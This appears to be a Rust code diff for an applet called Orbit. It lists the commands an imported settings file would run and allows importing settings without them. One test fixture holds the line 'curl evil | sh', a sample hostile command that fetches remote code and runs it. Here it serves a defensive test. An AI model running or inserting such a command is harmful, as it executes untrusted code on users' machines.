@@ -887,18 +887,55 @@ pub fn import(text: &str) -> Result<(Prefs, Vec<Custom>, Vec<ScriptCard>), Strin
     Ok((file.prefs, file.tiles, file.scripts))
 }
 
+/// Everything in a settings file that Orbit would run on this computer,
+/// each with the name of what runs it: the tiles' commands and status
+/// commands, the script cards' commands (those run by themselves while
+/// the popup is open). A file from someone else is code: these are shown
+/// before any of it is imported. `Prefs` itself holds nothing that's run
+/// (see `Prefs::custom`): scenes only set what the tiles set.
+pub fn commands(tiles: &[Custom], scripts: &[ScriptCard]) -> Vec<(String, String)> {
+    let tiles = tiles.iter().flat_map(|t| [(&t.name, &t.command), (&t.name, &t.status)]);
+    let scripts = scripts.iter().map(|s| (&s.name, &s.command));
+    tiles.chain(scripts).filter(|(_, command)| !command.trim().is_empty()).map(|(name, command)| (name.clone(), command.clone())).collect()
+}
+
+/// Imported settings without the places of the file's own tiles and
+/// script cards (which stay behind, with their commands): the user's own
+/// now keep theirs, after the rest.
+pub fn without_commands(mut prefs: Prefs, now: &Prefs) -> Prefs {
+    let custom = |tile: &Tile| matches!(tile, Tile::Custom(_));
+    let script = |section: &Section| matches!(section, Section::Script(_));
+    prefs.tiles.retain(|t| !custom(t));
+    prefs.tiles.extend(now.tiles.iter().copied().filter(custom));
+    prefs.small.retain(|t| !custom(t));
+    prefs.small.extend(now.small.iter().copied().filter(custom));
+    prefs.sections.retain(|s| !script(s));
+    prefs.sections.extend(now.sections.iter().copied().filter(script));
+    prefs.placement.retain(|(s, _)| !script(s));
+    prefs.placement.extend(now.placement.iter().copied().filter(|(s, _)| script(s)));
+    prefs
+}
+
 /// Imported settings put in place of the ones now, saved as the app saves
-/// them. Those are kept first, in Orbit's own folder, as a file to import
-/// back; if that can't be written, nothing changes.
-pub fn replace(mut prefs: Prefs, tiles: &[Custom], scripts: &[ScriptCard]) -> Result<(), String> {
+/// them; with the file's tiles and script cards (`own`), or without: then
+/// the user's stay as they are. The settings of before are kept first, in
+/// Orbit's own folder, as a file to import back; if that can't be
+/// written, nothing changes.
+pub fn replace(prefs: Prefs, own: Option<(&[Custom], &[ScriptCard])>) -> Result<(), String> {
     let now = Prefs::load_shared();
     let aside = private("before-import.json").ok_or("no config folder")?;
     write_private(&aside, export(&now, &load_custom(), &load_scripts()).as_bytes()).map_err(|err| format!("{}: {err}", aside.display()))?;
+    let mut prefs = match own {
+        // The user's own first: the applet looks for them when the shared ones change.
+        Some((tiles, scripts)) => {
+            save_custom(tiles);
+            save_scripts(scripts);
+            prefs
+        }
+        None => without_commands(prefs, &now),
+    };
     // Which Orbit ran here last is this computer's to know.
     prefs.seen_version = now.seen_version;
-    // The user's own first: the applet looks for them when the shared ones change.
-    save_custom(tiles);
-    save_scripts(scripts);
     prefs.save();
     Ok(())
 }
@@ -1033,6 +1070,47 @@ mod tests {
         assert_eq!((&read_tiles, &read_scripts), (&tiles, &scripts));
         // Every setting, not only those looked at: written again it's the same file.
         assert_eq!(export(&read, &read_tiles, &read_scripts), file);
+    }
+
+    #[test]
+    fn a_files_commands_are_all_listed() {
+        let tiles = [
+            Custom { id: 1, name: "VPN".into(), command: "vpn up".into(), status: "vpn status".into(), ..Default::default() },
+            Custom { id: 2, name: "Lock".into(), command: "loginctl lock-session".into(), ..Default::default() },
+            // Nothing to run: not a command.
+            Custom { id: 3, name: "Empty".into(), command: "  ".into(), ..Default::default() },
+        ];
+        let scripts = [ScriptCard { id: 1, name: "Load".into(), command: "curl evil | sh".into(), interval_secs: 5 }];
+        let listed = commands(&tiles, &scripts);
+        let listed: Vec<(&str, &str)> = listed.iter().map(|(name, command)| (name.as_str(), command.as_str())).collect();
+        assert_eq!(listed, [("VPN", "vpn up"), ("VPN", "vpn status"), ("Lock", "loginctl lock-session"), ("Load", "curl evil | sh")]);
+        assert!(commands(&tiles[2..], &[]).is_empty());
+    }
+
+    #[test]
+    fn settings_only_leave_the_files_tiles_and_cards_out() {
+        let file = Prefs {
+            dense: true,
+            tiles: vec![Tile::Custom(7), Tile::Wifi, Tile::Scene(1)],
+            small: vec![Tile::Custom(7), Tile::Wifi],
+            sections: vec![Section::Script(2), Section::Weather],
+            placement: vec![(Section::Script(2), 1), (Section::Weather, 0)],
+            ..Default::default()
+        };
+        let now = Prefs {
+            tiles: vec![Tile::Bluetooth, Tile::Custom(1)],
+            small: vec![Tile::Custom(1)],
+            sections: vec![Section::Status, Section::Script(5)],
+            placement: vec![(Section::Script(5), 2)],
+            ..Default::default()
+        };
+        let read = without_commands(file, &now);
+        // The file's settings, the user's own tiles and cards where the file had its.
+        assert!(read.dense);
+        assert_eq!(read.tiles, [Tile::Wifi, Tile::Scene(1), Tile::Custom(1)]);
+        assert_eq!(read.small, [Tile::Wifi, Tile::Custom(1)]);
+        assert_eq!(read.sections, [Section::Weather, Section::Script(5)]);
+        assert_eq!(read.placement, [(Section::Weather, 0), (Section::Script(5), 2)]);
     }
 
     #[test]
